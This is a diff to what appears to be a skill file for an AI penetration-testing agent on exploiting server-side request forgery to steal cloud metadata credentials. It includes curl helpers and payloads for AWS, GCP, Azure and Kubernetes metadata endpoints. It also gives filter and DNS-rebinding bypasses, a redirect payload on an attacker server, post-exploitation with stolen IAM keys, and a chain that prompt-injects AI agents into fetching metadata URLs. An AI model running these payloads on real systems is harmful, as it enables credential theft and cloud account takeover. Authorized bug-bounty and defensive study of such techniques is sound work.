@@ -133,27 +133,9 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-## Workflow Integration with openswarm
-
-This agent works alongside the openswarm MCP server and WSTG methodology:
-
-1. **Read the methodology** → `get_wstg_test("WSTG-INPV-19")` for baseline SSRF guidance
-2. **Check related prompt** → read `prompts/input-validation.md` for openswarm-specific workflow
-3. **Test execution** → Use Burp MCP (`burp_repeater`, `burp_scanner`, `burp_intruder`) for HTTP testing
-4. **Find vulnerabilities** → `log_finding()` or `findings_add_vuln()` to persist to SQLite
-5. **Log findings** → `findings_add_vuln(engagement_id, title, severity, ..., test_id="WSTG-INPV-19")`
-6. **Track coverage** → `track_test(engagement_id, test_id="WSTG-INPV-19", status="completed", notes=...)`
-7. **Chain findings** → `findings_add_chain()` to record multi-step attack paths
-8. **Generate report** → `findings_handoff()` for cross-session handoff or `generate_report()` for final output
-
-## Scope Notice
-
-- **Advisory mode** (default): You provide methodology, payloads, and analysis. The user executes commands.
-- **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
-
----
-
 ## Crown Jewel Targets
+
+Cloud metadata SSRF is Critical because the metadata server sits at a fixed link-local address inside every cloud instance, and the credential it serves is the instance's own IAM identity — turning any URL-fetch feature into account-level credential theft. Precedent: a webhook 303 redirect reached AWS metadata and returned live IAM keys (H1 #508459, Omise), a PDF-export iframe fetched metadata and embedded live AWS keys in a generated PDF (H1 #2262382, HackerOne, Critical 10.0), and a GCP metadata token plus kube-env escalated to root across infrastructure (H1 #341876, Shopify).
 
 | Cloud | Metadata endpoint | What you get |
 |---|---|---|
@@ -164,9 +146,9 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 | Azure | `169.254.169.254/metadata/instance` | Managed identity token |
 | Kubernetes | `kubernetes.default.svc/api/v1/` | Pod SA token → cluster access |
 
-Any SSRF on a cloud-hosted target is potentially Critical. The metadata server is always at the same IP.
+**What makes it pay:** a confirmed credential read (AccessKeyId/SecretAccessKey/token, or a Bearer OAuth token) that you validate against `sts get-caller-identity` or a resource call is Critical — it is account-level access, not a disclosure. Any SSRF on a cloud-hosted target is potentially Critical; the metadata server is always at the same IP.
 
----
+**Verified-exposure caveat:** no public H1 reports exist for Azure IMDS, DigitalOcean, Linode, Lambda env-var exfil, IMDSv2-token bypass, or gopher-to-metadata. Hunt those sub-classes with the technique + CVEs below, never fabricate a report ID.
 
 ## Attack Surface Signals
 
@@ -187,13 +169,12 @@ Any SSRF on a cloud-hosted target is potentially Critical. The metadata server i
 
 **Features that commonly cause SSRF:**
 - Image upload via URL
-- PDF/screenshot generation (headed browser)
-- Webhook registration / RSS/Atom feed import
+- PDF/screenshot generation (headed browser) — the HackerOne PDF-export iframe SSRF (H1 #2262382)
+- Webhook registration / RSS/Atom feed import — the Omise webhook 303-redirect SSRF (H1 #508459)
 - URL preview / link unfurling
 - JIRA/Confluence macro URL parameters
 - S3 pre-signed URL generation that fetches a URL first
-
----
+- DNS-rebind-prone fetch validators (H1 #1369312/#2115212 pattern)
 
 ## Step-by-Step Hunting Methodology
 
@@ -232,8 +213,10 @@ ssrf_fetch "http://169.254.169.254/latest/dynamic/instance-identity/document"
 
 Helper alias:
 ```bash
-ssrf_fetch() { curl -s -X POST https://target.com/api/fetch -H "Content-Type: application/json" -d "{\"url\": \"$1\"}"; }
+ssrf_fetch() { local url="$1"; curl -s -X POST https://target.com/api/fetch -H "Content-Type: application/json" -d "{\"url\": \"$url\"}"; }
 ```
+
+Verified precedent: webhook 303 redirect → role credentials (H1 #508459), PDF-export iframe → keys (H1 #2262382), IPv4-mapped-IPv6 bypass (H1 #2301565), image_host param (H1 #395521), readapi param (H1 #1108418), crossdomain.php url param (H1 #971590), consumerUri param (H1 #326040).
 
 ### Phase 4 — AWS IMDSv2 (token-required)
 
@@ -256,12 +239,15 @@ ssrf_fetch "http://localhost/env"
 ssrf_fetch "http://169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI"
 ```
 
+Verified precedent: SSRF reached `iam/security-credentials/ecsInstanceRole` (H1 #978823, Lab45).
+
 ### Phase 6 — GCP metadata server
 
 ```bash
 ssrf_fetch_gcp() {
+  local url="$1"
   curl -s -X POST https://target.com/api/fetch \
-    -d "{\"url\": \"$1\", \"headers\": {\"Metadata-Flavor\": \"Google\"}}"
+    -d "{\"url\": \"$url\", \"headers\": {\"Metadata-Flavor\": \"Google\"}}"
 }
 
 ssrf_fetch_gcp "http://metadata.google.internal/computeMetadata/v1/"
@@ -276,6 +262,8 @@ http://169.254.169.254/computeMetadata/v1/
 http://metadata/computeMetadata/v1/
 ```
 
+Verified precedent: Shopify's Exchange SSRF fetched GCP `/v1beta1` metadata (no Metadata-Flavor header needed) for a SA OAuth token + kube-env with Kubelet cert/key → root across instances (H1 #341876); headless-Chrome SSRF (H1 #530974), upload-function leak (H1 #549882).
+
 ### Phase 7 — Azure IMDS
 
 ```bash
@@ -283,6 +271,7 @@ ssrf_fetch "http://169.254.169.254/metadata/instance?api-version=2021-02-01"
 ssrf_fetch "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
 # Requires header: Metadata: true
 ```
+No verified public H1 for Azure IMDS — target with the technique and document CVE/writeup references instead.
 
 ### Phase 8 — Kubernetes service account token
 
@@ -291,6 +280,8 @@ ssrf_fetch "http://kubernetes.default.svc/api/v1/"
 ssrf_fetch "file:///var/run/secrets/kubernetes.io/serviceaccount/token"
 ssrf_fetch "file:///var/run/secrets/kubernetes.io/serviceaccount/ca.crt"
 ```
+
+Verified precedent: kube/cloud-controller-manager half-blind SSRF upgraded to full SSRF reaching the metadata API for cloud credential theft in managed K8s (H1 #776017, Kubernetes); kube-apiserver cloudprovider SSRF (H1 #941178).
 
 ### Phase 9 — IP bypass techniques
 
@@ -310,6 +301,8 @@ echo '<?php header("Location: http://169.254.169.254/latest/meta-data/"); ?>' > 
 ssrf_fetch "https://your-server.com/r.php"
 ```
 
+**DNS rebinding:** validators that resolve the host once are defeated by a rebinding service (1u.ms pattern) — the check saw a public IP, the actual fetch resolved to 169.254.169.254 (H1 #1369312 = CVE-2021-22969; Burp MCP server DNS-rebinding SSRF H1 #3176157; Nextcloud DNS-pin bypass H1 #2115212).
+
 ### Phase 10 — Post-exploitation with stolen IAM credentials
 
 ```bash
@@ -328,9 +321,7 @@ aws ssm describe-parameters
 
 **IMPORTANT:** Only enumerate permissions. Do not modify resources. Document and report.
 
----
-
-## Automation
+## Payload & Detection Patterns
 
 ```bash
 # SSRFire — automated SSRF scanner with cloud payloads
@@ -343,39 +334,157 @@ interactsh-client -v
 ffuf -u "https://target.com/api/fetch?url=FUZZ" -w cloud_metadata_paths.txt -fc 400,404 -v
 ```
 
----
+**Detection signatures — what a successful metadata read looks like:**
+- AWS: response contains `"Code" : "Success"` with `AccessKeyId`/`SecretAccessKey`/`Token` fields.
+- GCP: response contains `"access_token"` and `"token_type": "Bearer"`.
+- K8s: `/api/v1/namespaces` returns a namespace list.
+- ECS: `AWS_CONTAINER_CREDENTIALS_RELATIVE_URI` present in an env dump → hit `169.254.170.2$URI`.
+- Metadata-fingerprint responses: `server: EC2ws` header (H1 #2301565), instance-identity document JSON.
 
-## Chain Table
+**Redirect-chain payloads:** attacker-hosted URL that 303-redirects to the metadata endpoint — defeats scheme/host allowlists that only validate the first hop (H1 #508459).
 
-| Finding | Chain to | Impact |
-|---|---|---|
-| IMDSv1 SSRF | IAM credential exfil | Critical |
-| IAM credentials | s3:GetObject on all buckets | Critical |
-| IAM credentials | secretsmanager → API keys, DB passwords | Critical |
-| GCP metadata token | Cloud resource access | Critical |
-| K8s SA token | Cluster-level API access | Critical |
-| user-data script | Hardcoded secrets in startup script | Critical |
-| SSRF to internal HTTP | Internal API access, pivot | High |
+**IPv4-mapped-IPv6 payload:** `http://[::ffff:a9fe:a9fe]/` (169.254.169.254) — evades literal-IP denylists (H1 #2301565).
 
----
+## Common Root Causes
 
-## Validation
+1. **Server-side URL fetching with no destination policy** — any feature that fetches user-supplied URLs (webhooks, imports, previews, PDF renderers) reaches link-local metadata unless blocked (H1 #508459, #2262382, #395521, #1108418).
+2. **Redirects followed without re-validation** — an attacker-hosted 303 redirect lands the fetch on the metadata IP even when the initial URL was allowed (H1 #508459).
+3. **Incomplete IP denylists** — literal `169.254.169.254` blocked but hex/decimal/IPv4-mapped-IPv6/DNS forms pass (H1 #2301565; #971590, #326040).
+4. **DNS validation TOCTOU** — host allowed at validation time, rebinding to link-local at fetch time (H1 #1369312 = CVE-2021-22969, #2115212).
+5. **IMDSv1 left enabled** — instances default/remain on v1, making the two-step IMDSv2 token flow unnecessary.
+6. **Cloud metadata concealment absent** — the platform itself doesn't proxy/filter metadata; GCP required a metadata-concealment proxy after the Shopify root-access chain (H1 #341876).
+7. **Headless-browser/PDF renderers as SSRF engines** — screenshots and PDF exports run a browser server-side that fetches the injected URL (H1 #2262382, #530974).
 
-- ✅ **Confirmed SSRF to metadata:** Response contains `"Code" : "Success"` with `AccessKeyId` field
+## Bypass Techniques
 
-- ✅ **Confirmed IAM key validity:** `aws sts get-caller-identity` returns an ARN
+Each maps to verified precedent where available.
 
-- ✅ **Confirmed GCP token:** Response contains `"access_token"` and `"token_type": "Bearer"`
+- **Literal-IP denylist** → hex (`0xA9FEA9FE`), decimal (`2852039166`), octal (`0177.0.0.01`), IPv4-mapped-IPv6 (`[::ffff:a9fe:a9fe]`) (H1 #2301565).
+- **Host/scheme allowlist** → attacker-hosted 303 redirect to the metadata IP (H1 #508459); `nip.io`/DNS services resolving to link-local.
+- **SSRF validators that resolve once** → DNS rebinding (1u.ms pattern) (H1 #1369312 = CVE-2021-22969; #2115212 Nextcloud; #3176157 Burp MCP).
+- **Redirect-following disabled?** → direct metadata URL in the parameter if the param is not filtered at all; `file://` for K8s token paths; gopher for multi-step ECS/IMDSv2 flows where the fetcher supports it.
+- **IMDSv2 token gate** → IMDSv1 fallback (many instances still allow v1); header-injection to add `X-aws-ec2-metadata-token` if custom headers are allowed.
+- **Metadata-Flavor header required (GCP)** → old instances answer `/v1beta1` without the header (H1 #341876); try `metadata` bare hostname and `169.254.169.254/computeMetadata/v1/`.
 
-- ✅ **Confirmed K8s token:** `/api/v1/namespaces` returns namespace list
+## Gate 0 Validation
 
-### Severity assessment
+Before writing the report, classify the finding as **EXPLOITED** vs **POTENTIAL**:
 
-All cloud metadata SSRF leading to credential theft is **Critical (CVSS 9.8+)**. Payout range: $10k–$100k+. Do not underreport.
+**EXPLOITED (demo'd impact — reportable):**
+- **Confirmed credential read** — the SSRF response contains a valid `AccessKeyId`/`SecretAccessKey`/`Token` (AWS), a `token_type: Bearer` access_token (GCP), a K8s service-account token, or an ECS task-role credential object.
+- **Credential validated** — `aws sts get-caller-identity` (or equivalent GCP/Azure call) returns an ARN/identity, proving the key is live and its role scoped.
+- **Data impact demonstrated** — the stolen identity read an S3 bucket, SecretsManager secret, or metadata user-data script containing secrets (read-only proof only).
 
-### Related skills
+**POTENTIAL (not EXPLOITED — blocked or unconfirmed):**
+- SSRF confirmed (OOB callback) but the metadata endpoints are blocked — report the SSRF at its own severity, do not claim credential theft.
+- Metadata endpoint reached but returned no credentials (no role attached, v2 enforced, header missing).
+- DNS-rebinding validation works but the fetcher pinned/retried and never hit link-local.
+- Potential is reportable as the underlying SSRF; credential-theft claims require an actual credential object in the response.
 
-Cross-reference: `hunt-ssrf` (for general bypass techniques), `hunt-llm-ai` (for SSRF via AI agent tool calls), `hunt-oauth` (if IAM keys include OAuth/OIDC secrets).
+**Required proof for the report:**
+- The exact request → response pair showing the credential fields verbatim (redact the live secret in the final report; keep it in evidence).
+- The `sts get-caller-identity` output proving validity (ARN + account).
+- For blind/OOB SSRF: the interactsh/Collaborator interaction log.
+- Note: do NOT cite the case-study narrative claiming #341876/#2262382 used 169.254.169.254 — #341876 is GCP metadata.
+
+## Real Impact Examples
+
+**Scenario A — Webhook redirect → full AWS account access (H1 #508459, Omise).**
+An attacker-controlled webhook URL triggered a server-side 303 redirect to `http://169.254.169.254/latest/meta-data/iam/security-credentials/<role>`, returning the instance role's temporary `AccessKeyId`, `SecretAccessKey`, and session token. With those the attacker could impersonate the role against every AWS API the role was granted — S3, EC2, and beyond — converting a URL-fetch feature into account-level credential theft. Lesson: validate the final hop, not just the first.
+
+**Scenario B — PDF export → live IAM keys in cleartext (H1 #2262382, HackerOne, Critical).**
+Injecting an `<iframe>` into a report-template element made the server-side PDF renderer fetch the EC2 metadata endpoint; the generated PDF then contained live AWS credentials in plaintext, giving the attacker everything needed to launch instances or read S3 buckets in the target account. Lesson: headed-browser/PDF renderers are full SSRF engines; they render the fetched URL's body into the output artifact.
+
+**Scenario C — DNS rebinding defeats IP-blocklist SSRF controls (H1 #1369312 = CVE-2021-22969, Concrete CMS).**
+An application that blocked direct requests to the metadata IP was bypassed by DNS rebinding (1u.ms): the SSRF validator saw a public IP while the actual fetch resolved to 169.254.169.254, exposing the IAM keys under which the app ran. Lesson: blocklist-based SSRF defenses cannot be trusted against rebinding — the resolution and the fetch must be pinned.
+
+**Scenario D — GCP metadata token + kube-env → full infrastructure root (H1 #341876, Shopify).**
+A storefront screenshot feature fetched GCP's `/v1beta1` metadata endpoint (no `Metadata-Flavor` header needed), leaking the instance service-account OAuth token and, via the recursive attributes endpoint, `kube-env` containing the Kubelet certificate and private key. The chain escalated to root across the affected infrastructure subset and forced the vendor to deploy a metadata-concealment proxy fleet-wide. Lesson: GCP v1beta1 metadata without the header is reachable by default; conceal the endpoint, don't rely on header requirements.
+
+**Scenario E — Managed-K8s controller SSRF → cloud metadata API (H1 #776017, Kubernetes).**
+A half-blind SSRF in `kube/cloud-controller-manager` could be upgraded to fully crafted HTTP requests, reaching the metadata API at 169.254.169.254 to harvest cloud credentials, then use them for lateral movement and RCE in managed-K8s environments. Lesson: control-plane components run with the cloud role; an SSRF there is a credential-theft primitive.
+
+## Disclosed Report Citations
+
+Verified via `https://hackerone.com/reports/{ID}.json` (public title required) and NVD REST API 2.0 (`totalResults >= 1`). Coverage: **21 verified H1 (cloud-metadata class) + 4 adjacent H1 + 4 verified CVEs (1 in-class) + 0 fabricated**. Titles reproduced verbatim from the APIs. No dollar amounts.
+
+**AWS IMDSv1 — EC2 metadata / IAM credential theft:**
+- **#1624140** — "SSRF to read AWS metaData at https://█████/ [HtUS]" (U.S. Dept Of Defense, 2022).
+- **#1623685** — "SSRF ACCESS AWS METADATA - █████" (U.S. Dept Of Defense, 2022).
+- **#508459** — "SSRF in webhooks leads to AWS private keys disclosure" (Omise, 2019).
+- **#2262382** — "Server Side Request Forgery (SSRF) via Analytics Reports" (HackerOne, 2023) — Critical 10.0.
+- **#2301565** — "Server Side Request Forgery (SSRF) in webhook functionality" (HackerOne, 2024).
+- **#395521** — "SSRF vulnerability on proxy.duckduckgo.com (access to metadata server on AWS)" (DuckDuckGo, 2018).
+- **#1108418** — "SSRF allows reading AWS EC2 metadata using "readapi" variable in Streamlabs Cloudbot" (Logitech, 2021).
+- **#1189367** — "Full read SSRF in www.evernote.com that can leak aws metadata and local file inclusion" (Evernote, 2021).
+- **#643278** — "SSRF in the Custom Integration Webhook discloses AWS metadata" (Dynatrace, 2019).
+- **#1055823** — "SSRF By adding a custom integration on console.helium.com" (Helium, 2020).
+- **#971590** — "SSRF on http://www.███████/crossdomain.php via url parameter" (Sony, 2020).
+- **#326040** — "SSRF on █████████ Allowing internal server data access" (U.S. Dept Of Defense, 2018).
+- **#53088** — "SSRF vulnerability (access to metadata server on EC2 and OpenStack)" (Phabricator, 2015).
+
+**AWS ECS task-role credentials:**
+- **#978823** — "SSRF to AWS file read" (Lab45, 2020).
+
+**GCP metadata:**
+- **#341876** — "SSRF in Exchange leads to ROOT access in all instances" (Shopify, 2018) — GCP `/v1beta1`, SA token + kube-env.
+- **#530974** — "Server-Side Request Forgery using Javascript allows to exfill data from Google Metadata" (Snapchat, 2019).
+- **#549882** — "SSRF  leaking internal google cloud data through upload function [SSH Keys, etc..]" (Vimeo, 2019).
+
+**DNS rebinding → metadata:**
+- **#1369312** — "SSRF mitigation bypass using DNS Rebind attack" (Concrete CMS, 2021) — = CVE-2021-22969.
+- **#3176157** — "DNS Rebinding SSRF in Burp Suite MCP Server Enables Internal Network Access via send_http1_request Tool" (PortSwigger, 2025).
+
+**Kubernetes / k8s control-plane SSRF → metadata:**
+- **#776017** — "Half-Blind SSRF found in kube/cloud-controller-manager can be upgraded to complete SSRF (fully crafted HTTP requests) in vendor managed k8s service." (Kubernetes, 2020).
+- **#941178** — "SSRF for kube-apiserver cloudprovider scene" (Kubernetes, 2020).
+
+**Adjacent (verified; metadata/credential theft not proven from public body):**
+- **#2697592** — "SSRF and secret key disclosure found on Turbonomic endpoint" (IBM, 2024).
+- **#1410214** — "Bypassing domain deny_list rule in Smokescreen via trailing dot leads to SSRF" (Stripe, 2021).
+- **#2115212** — "DNS pin middleware can be tricked into DNS rebinding allowing SSRF" (Nextcloud, 2023).
+- **#1702864** — "SSRF via filter bypass due to lax checking on IPs" (Nextcloud, 2022).
+
+**CVEs (NVD-verified):**
+- **CVE-2021-22969** — Concrete CMS <8.5.7 SSRF mitigation bypass via DNS rebinding → fetch cloud IaaS IAM keys (in-class; ties to #1369312).
+- **CVE-2019-19781** — Citrix ADC/Gateway path traversal; public exploit chains reach AWS IMDS (chain-relevant, not metadata-specific — verify before citing as metadata-specific).
+- **CVE-2020-14882** — Oracle WebLogic Console unauth SSRF/RCE; chains hit 169.254.169.254 (same caveat).
+- **CVE-2021-40438** — Apache `mod_proxy` SSRF (crafted request-uri-path to arbitrary origin) — generic SSRF that can reach metadata (same caveat).
+
+**Excluded (unverifiable / wrong-class — never cite):**
+- **#1087380, #193871, #1007303, #179693** — 404 on the H1 JSON API.
+- ~30 additional candidate IDs returned 404 — do not fabricate; the verified list above is complete.
+- **#299403** (RTLO domain spoofing), **#226756** (FFmpeg local file disclosure), **#247680, #1132378** (general SSRF/arbitrary file read, metadata only mentioned in passing) — wrong class.
+- **Azure IMDS / DigitalOcean / Linode / Lambda env-var exfil / IMDSv2-token bypass / gopher-to-metadata** — no verified public H1 reports exist; target with technique + CVEs, never invent an ID.
+
+**Advanced bypass techniques — linked reports:**
+- Webhook/redirect → IMDS → #508459.
+- PDF-export iframe → IMDS → #2262382.
+- IPv4-mapped-IPv6 → #2301565.
+- DNS rebinding → #1369312 (CVE-2021-22969), #2115212, #3176157.
+- GCP headerless v1beta1 → #341876.
+- K8s control-plane SSRF → #776017, #941178.
+
+## Validation Subagent
+
+Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
+
+1. Pass all evidence (SSRF endpoint/param, request→response pairs, any recovered credential) to the subagent.
+2. The subagent must independently re-run the PoC against the live target: re-fetch the metadata path, re-validate the credential via `sts get-caller-identity` (or GCP/Azure equivalent) — not restate the hypothesis.
+3. For blind/OOB SSRF, the subagent must start an interactsh listener and demonstrate the callback before the finding is logged.
+4. Verify the credential is real and live (valid ARN/identity) and document its IAM scope read-only.
+5. Only after validation succeeds, capture evidence (redacting live secrets), assign severity, and log the finding.
+
+This gate prevents "SSRF to internal IP" (no credential, lower severity), stale/rotated-key claims, and unreproducible metadata reads from entering the report.
+
+## Related Skills & Chains
+
+- **`hunt-ssrf`** — general SSRF technique, detection, and the wider bypass table; this skill is the cloud-metadata specialization. Chain primitive: any confirmed SSRF → apply this skill's metadata paths → IAM keys (H1 #508459, #2262382).
+- **`cloud-iam-deep`** — post-credential IAM privilege escalation once you hold an exposed key (owned by that skill). Chain primitive: stolen instance role key → `cloud-iam-deep` priv-esc paths → wider account access.
+- **`hunt-k8s`** — K8s SA-token exfil and control-plane SSRF chain into cluster access (H1 #776017, #941178). Chain primitive: control-plane SSRF → metadata API → cloud role → cluster credentials.
+- **`hunt-llm-ai`** — AI agent fetch/browse tools and MCP servers are an SSRF entry; prompt-injected "fetch this URL" reaches metadata (chain via that skill's tool-abuse phase). Chain primitive: agent prompt injection → tool call to 169.254.169.254 → IAM keys.
+- **`hunt-oauth`** — if the stolen IAM/cloud identity maps to OAuth/OIDC flows, chain token-use across resources. Chain primitive: leaked GCP SA OAuth token → OAuth-scoped resource access.
+- **`security-arsenal`** — `SSRFire`, `interactsh-client`, `ffuf` with cloud-metadata wordlists, `aws` CLI for post-exploitation validation.
 
 ---
 
